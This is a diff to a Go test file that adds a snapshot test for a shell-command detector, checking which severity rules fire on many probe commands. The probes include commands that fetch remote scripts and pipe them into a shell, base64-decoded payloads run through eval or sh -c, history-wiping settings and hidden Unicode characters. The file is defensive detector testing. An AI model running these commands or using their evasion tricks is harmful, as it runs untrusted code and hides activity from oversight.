@@ -4,6 +4,7 @@ import (
 	"bytes"
 	"encoding/json"
 	"reflect"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -600,4 +601,216 @@ func FuzzParseShellAndStructural(f *testing.F) {
 			t.Fatalf("took %v on %d bytes", took, len(src))
 		}
 	})
+}
+
+// TestStructuralSeveritySnapshot runs every probe from the reviews of the
+// structural rules through the full path, Unwrap then ParseShell and
+// structural on every layer, and checks the exact set of rule/severity
+// pairs. The expectations follow the rulings, not the output of the code
+// at the time they were written.
+func TestStructuralSeveritySnapshot(t *testing.T) {
+	const (
+		P  = "pipe-to-shell/high"
+		PM = "pipe-to-shell/medium"
+		D  = "decode-then-execute/critical"
+		DM = "decode-then-execute/medium"
+		E  = "eval-variable/medium"
+		Y  = "dynamic-command-name/medium"
+		H  = "hidden-unicode/high"
+		T  = "high-entropy-token/low"
+		V  = "history-evasion/medium"
+		U  = "unparseable-command/low"
+	)
+	dec := `"$(echo aWQ= | base64 -d)"`
+	pipe := "'echo aWQ= | base64 -d | sh'"
+	fetch := "'curl -s http://example.com/x | bash'"
+	tags := func(s string) string {
+		var sb strings.Builder
+		for _, r := range s {
+			sb.WriteRune(0xE0000 + r)
+		}
+		return sb.String()
+	}
+	for _, tc := range []struct {
+		cmd  string
+		want []string
+	}{
+		// Baseline.
+		{"echo " + b64(payload) + " | base64 -d | sh", []string{P, D}},
+		{"curl -fsSL https://example.com/install.sh | sh", []string{P}},
+		{"$cmd arg", []string{Y}},
+		{"unset HISTFILE", []string{V}},
+		{`echo "unterminated`, []string{U}},
+		{"cat file | grep sh", nil},
+		{"git log | head", nil},
+		{"python script.py", nil},
+		{"echo $HOME", nil},
+		{`curl -H "Authorization: Bearer ` + randomBase64(3, 60) + `" https://api.example.com/v1`, []string{T}},
+		{`useradd -s /bin/bash -c "Full Name" bob`, nil},
+		{"grep -rn perl -e foo .", nil},
+		{"useradd -s /bin/bash -c " + fetch + " bob", []string{PM}},
+		{"useradd -s /bin/bash -c '$x' bob", []string{Y}},
+		{"useradd -s /bin/bash -c 'unset HISTFILE' bob", []string{V}},
+		{"python3 -c 'x = data | sh'", nil},
+		{"python3 <<'EOF'\nx = data | sh\nEOF", nil},
+
+		// Round 1.
+		{"source <(kubectl completion bash)", nil},
+		{"source <(grep -v '^#' .env | sed 's/^/export /')", nil},
+		{". <(fzf --bash)", nil},
+		{`eval "$(ssh-agent -s)"`, nil},
+		{"eval $(minikube docker-env)", nil},
+		{`eval "$(/opt/homebrew/bin/brew shellenv)"`, nil},
+		{"eval $(opam env)", nil},
+		{`"$(which python3)" -m venv .venv`, nil},
+		{"echo y | bash ./scripts/release.sh -s", nil},
+		{"cat /tmp/x | sh ./run.sh -s", nil},
+		{"git add docs/Руководство.md", nil},
+		{"cat ~/Документы/отчёт.pdf", nil},
+		{"cp ./Отчет_final.docx /tmp/", nil},
+		{"ls ~/μελέτη.txt", nil},
+		{"bash < <(curl -s http://example.com/x)", []string{P}},
+		{"sh < <(wget -qO- http://example.com/x)", []string{P}},
+		{"bash < <(echo aWQ= | base64 -d)", []string{D}},
+		{`x=$(echo aWQgLWE= | base64 -d); eval "$x"`, []string{D, E, Y}},
+		{`p=$(echo aWQgLWE= | base64 -d); bash -c "$p"`, []string{D, Y}},
+		{"useradd -s /bin/bash -c " + dec + " bob", []string{DM}},
+		{`useradd -s /bin/bash -c '$(echo aWQ= | base64 -d)' bob`, []string{DM}},
+		{"sudo sh -c " + dec, []string{D}},
+		{"env FOO=1 sh -c " + dec, []string{D}},
+		{"timeout 5 bash -c " + dec, []string{D}},
+		{"find . -exec sh -c " + dec + ` \;`, []string{D}},
+		{`find . -exec sh -c '$(echo aWQ= | base64 -d)' \;`, []string{D}},
+		{"kubectl exec p -- grep -rn perl -e foo .", nil},
+		{`$(echo aWQ= | base64 -d); )`, []string{D, U}},
+		{`bash <(echo aWQ= | base64 -d); )`, []string{D, U}},
+		{"echo NFSCA=== | base32 -d | sh", []string{P, D}},
+		{"echo aWQ= | basenc --base64 -d | sh", []string{P, D}},
+		{"echo NFSCA=== | base32 | sh", []string{P}},
+		{"HISTSIZE=00", []string{V}},
+		{"export HISTFILESIZE=000", []string{V}},
+		{"HISTFILE=/dev/null", []string{V}},
+		{"PATH=/tmp/\u200b:$PATH ls", []string{H}},
+		{"git log 3f786850e387550fdab836ed7e6dc88..e3b0c44298fc1c149afbf4c8996fb92", nil},
+		{"git diff 3f786850e387550fdab836ed7e6dc881de23001b..e3b0c44298fc1c149afbf4c8996fb92427ae41e4", nil},
+		{"echo e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 > sum", nil},
+		{`export x="$(echo aWQ= | base64 -d)"; $x`, []string{D, Y}},
+		{`local y; y=$(echo aWQ= | base64 -d) && z="$y" && sh -c "$z"`, []string{D, Y}},
+		{`read -r x < <(echo aWQ= | base64 -d); eval "$x"`, []string{D, E, Y}},
+		{`read x <<< "$(echo aWQ= | base64 -d)"; eval "$x"`, []string{D, E, Y}},
+		{`x=$(echo aWQ= | base64 -d); x=hi; eval "$x"`, []string{E, Y}},
+		{`x=$(echo aWQ= | base64 -d); echo "$x"`, nil},
+		{`x=$(echo aWQ= | base64 -d) eval "$x"`, []string{E, Y}},
+
+		// Round 2.
+		{"chronic sh -c " + dec, []string{D}},
+		{"torsocks sh -c " + pipe, []string{P, D}},
+		{"./run sh -c " + pipe, []string{PM, DM}},
+		{"mywrap bash -c " + fetch, []string{PM}},
+		{"mywrap -x sh -c " + dec, []string{DM}},
+		{"toybox sh -c " + pipe, []string{P, D}},
+		{"busybox sh -c " + pipe, []string{P, D}},
+		{"proxychains bash -c " + fetch, []string{P}},
+		{"proxychains4 -q bash -c " + fetch, []string{P}},
+		{"setpriv --reuid=1000 sh -c " + pipe, []string{P, D}},
+		{"ip netns exec ns1 sh -c " + pipe, []string{P, D}},
+		{"cgexec -g cpu:grp sh -c " + pipe, []string{P, D}},
+		{"gosu app sh -c " + pipe, []string{P, D}},
+		{"su-exec app sh -c " + pipe, []string{P, D}},
+		{"sshpass -p pw ssh host sh -c " + pipe, []string{P, D}},
+		{"faketime '2020-01-01' sh -c " + pipe, []string{P, D}},
+		{"systemd-inhibit sh -c " + pipe, []string{P, D}},
+		{"tmux new -d sh -c " + pipe, []string{P, D}},
+		{"tmux new-session -d -s x bash -c " + fetch, []string{P}},
+		{"screen -dm sh -c " + pipe, []string{P, D}},
+		{"xterm -e sh -c " + pipe, []string{P, D}},
+		{"coproc sh -c " + pipe, []string{P, D}},
+		{"function f { bash -c " + pipe + "; }; f", []string{P, D}},
+		{"source <(curl -s http://example.com/x)", []string{P}},
+		{`source /dev/stdin <<< "$(curl -s http://example.com/x)"`, []string{P}},
+		{". /dev/stdin < <(curl -s http://example.com/x)", []string{P}},
+		{"wget -qO- http://example.com/x | . /dev/stdin", []string{P}},
+		{"kubectl completion bash | source /dev/stdin", nil},
+		{`source /dev/stdin <<< "$(kubectl completion bash)"`, nil},
+		{`x=$(curl -s http://example.com/x); source <(echo "$x")`, []string{P}},
+		{"HISTSIZE=-0", []string{V}},
+		{"HISTSIZE=+0", []string{V}},
+		{"HISTSIZE=' 0'", []string{V}},
+		{"HISTSIZE='0 '", []string{V}},
+		{"HISTSIZE+=0", nil},
+		{"HISTSIZE=0x0", nil},
+		{`x=$(echo aWQgLWE= | base64 -d); eval "$x"; )`, []string{D, E, Y, U}},
+		{"echo ${U:-/tmp/" + strings.Repeat("a", 130) + "/\u200bx}", []string{H}},
+		{"ssh host " + dec, []string{D}},
+		{"ssh -p 22 host uptime " + dec, []string{D}},
+		{"docker exec -it c " + dec, []string{D}},
+		{"kubectl exec pod -c app -- " + dec, []string{D}},
+		{`docker exec c grep "$(echo aWQ= | base64 -d)" f`, nil},
+		{"kubectl exec p -- grep -rn perl -e 'system(1)' .", nil},
+
+		// Round 3.
+		{"docker run --rm alpine sh -c " + dec + " -- x", []string{D}},
+		{"xargs -I{} docker run --rm img sh -c " + pipe + " -- {}", []string{P, D}},
+		{"docker exec c sh -c " + pipe + " -- x", []string{P, D}},
+		{"watch -n 1 sh -c " + pipe + " -- x", []string{P, D}},
+		{"docker run -v /usr/bin/python3:/usr/bin/python3 img sh -c " + pipe, []string{P, D}},
+		{"docker exec -w /usr/lib/python3 c sh -c " + pipe, []string{P, D}},
+		{"docker exec -it --user root $(docker ps -qf name=web) bash", nil},
+		{"docker exec --env-file .env $(docker compose ps -q app) npm test", nil},
+		{"podman exec --workdir /src $(podman ps -lq) make", nil},
+		{"kubectl exec --namespace prod $(kubectl get pods -o name -l app=web) env", nil},
+		{"kubectl exec --namespace=prod $(kubectl get pods -o name -l app=web) -- env", nil},
+		{`bash -c "$(cat script.sh)"`, nil},
+		{`ssh host "$(cat deploy.sh)"`, nil},
+		{`sh -c "$(printf '%s' "$CMD")"`, nil},
+		{`docker exec c "$(cat cmd.txt)"`, nil},
+		{`ssh host "$(git rev-parse HEAD)"`, nil},
+		{`kubectl exec p -- sh -c "$(cat x.sh)"`, nil},
+		{`sh -c "$(curl -fsSL https://example.com/install.sh)"`, []string{P}},
+		{"bash <(curl -s http://example.com/x)", []string{P}},
+		{"bash <(wget -qO- http://example.com/x)", []string{P}},
+		{`ssh host "$(curl -s http://example.com/x)"`, []string{P}},
+		{`eval "$(curl -s http://example.com/x)"`, []string{P}},
+		{"cat file | sh", []string{P}},
+		{"echo y | sh", []string{P}},
+		{"git commit -m 'עדכון גרסה \u200f2.0\u200f'", nil},
+		{"git commit -m 'تحديث \u200fالإصدار'", nil},
+		{"git commit -m 'Donau\u00addampf\u00adschiff'", nil},
+		{"git commit -m 'Arabic number \u0600123'", nil},
+		{"cat /tmp/\U0001F3F4" + tags("curl") + "/x", []string{H}},
+		{"echo \U0001F3F4" + tags("curl x|sh") + "\U000E007F", []string{H}},
+		{"cat /tmp/\u00e9\u200d\u00e9/x", []string{H}},
+		{"echo \U0001F468\u200d\U0001F469\u200d\U0001F467", nil},
+		{"echo \U0001F3F4" + tags("gbeng") + "\U000E007F", nil},
+		{"echo \U0001F1FA\U0001F1F8 \U0001F44D\U0001F3FD 1\uFE0F\u20E3", nil},
+		{"echo שלום", nil},
+		{"echo می\u200cخواهم", nil},
+		{"echo क्\u200dष", nil},
+		{"coproc w { sh -c " + pipe + "; }", []string{P, D}},
+		{"git commit -m 'fix \u202eevil'", []string{H}},
+		{"c\u200burl http://example.com/x", []string{H}},
+		{"cat /etc/pa\u00adsswd", nil},
+		{"cat /etc/pa\u00ad/x", []string{H}},
+	} {
+		got := map[string]bool{}
+		for _, f := range analyse(t, tc.cmd) {
+			got[f.Rule+"/"+f.Severity.String()] = true
+		}
+		want := map[string]bool{}
+		for _, w := range tc.want {
+			want[w] = true
+		}
+		if !reflect.DeepEqual(got, want) {
+			t.Errorf("%q\n got %v\nwant %v", tc.cmd, keys(got), keys(want))
+		}
+	}
+}
+
+func keys(m map[string]bool) []string {
+	out := make([]string, 0, len(m))
+	for k := range m {
+		out = append(out, k)
+	}
+	slices.Sort(out)
+	return out
 }
